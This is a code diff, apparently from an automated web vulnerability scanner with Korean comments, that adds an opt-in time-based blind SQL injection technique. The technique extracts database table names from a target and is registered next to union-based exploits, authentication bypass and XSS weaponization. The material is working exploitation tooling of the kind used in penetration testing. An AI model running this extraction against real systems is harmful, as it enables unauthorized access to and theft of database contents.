@@ -15,8 +15,8 @@ from typing import Any, Callable
 
 from ..core.finding import VULN_IDOR, VULN_SQLI, VULN_XSS, Finding
 from ..verify.exploit import (
-    BlindBooleanExtractor, UnionExploitBuilder, attach_auth_bypass,
-    detect_db_engine,
+    BlindBooleanExtractor, TimeBlindExtractor, UnionExploitBuilder,
+    attach_auth_bypass, detect_db_engine,
 )
 
 
@@ -162,6 +162,28 @@ def _xss_attempt(f: Finding, session=None, delay: float = 0.0) -> TechniqueResul
     return TechniqueResult("xss_weaponize", False, "브라우저 실행 미확인 — 완성형 불가")
 
 
+def _blind_time_attempt_factory(db_engine: str, sleep_s: float):
+    def _attempt(f: Finding, session=None, delay: float = 0.0) -> TechniqueResult:
+        """시간 기반 블라인드(opt-in 최후 폴백): 응답차·에러·불리언차 모두 없을 때
+        '참이면 지연'을 오라클로 값 추출. 느리고 지터 민감 → 명시 opt-in 일 때만."""
+        from ..detectors.base import InjectionTarget
+        loc = f.location
+        tgt = InjectionTarget(url=loc.get("url", ""), param=loc.get("param", ""),
+                              method=loc.get("method", "GET"), kind="query")
+        eng = db_engine or detect_db_engine(f) or "MySQL"
+        bx = TimeBlindExtractor(delay=delay, db_engine=eng, sleep_s=sleep_s)
+        tables = bx.extract(
+            session, tgt,
+            "(SELECT group_concat(name) FROM sqlite_master WHERE type='table')")
+        if not tables:
+            return TechniqueResult("blind_time", False, "시간 오라클 보정/추출 실패")
+        return TechniqueResult("blind_time", True,
+                               f"시간 기반 블라인드로 추출: {tables}",
+                               {"type": "blind", "method": "time", "engine": eng,
+                                "tables": tables})
+    return _attempt
+
+
 def _idor_applies(f: Finding) -> bool:
     return f.vuln_type == VULN_IDOR
 
@@ -201,8 +223,19 @@ DEFAULT_TECHNIQUES: list[Technique] = [
 
 
 class TechniqueRegistry:
-    def __init__(self, techniques: list[Technique] | None = None) -> None:
+    def __init__(self, techniques: list[Technique] | None = None,
+                 include_time_blind: bool = False, db_engine: str = "MySQL",
+                 time_sleep_s: float = 2.0) -> None:
+        """include_time_blind: 시간 기반 블라인드를 **최후 폴백**으로 추가(opt-in).
+        느리고 지터에 민감하며 연약 타깃에 부하를 주므로 기본은 꺼둔다. SQLite 는
+        sleep 미지원이라 실효가 낮음 — MySQL/PostgreSQL 대상에서만 권장."""
         self.techniques = list(techniques if techniques is not None else DEFAULT_TECHNIQUES)
+        if include_time_blind:
+            self.techniques.append(Technique(
+                "blind_time", VULN_SQLI,
+                "시간 기반 블라인드(opt-in): 응답차·에러·불리언차 모두 없을 때 '참이면 "
+                "지연'을 오라클로 값 추출 — 느린 최후 폴백",
+                _blind_applies, _blind_time_attempt_factory(db_engine, time_sleep_s)))
 
     def register(self, t: Technique) -> None:
         self.techniques.append(t)
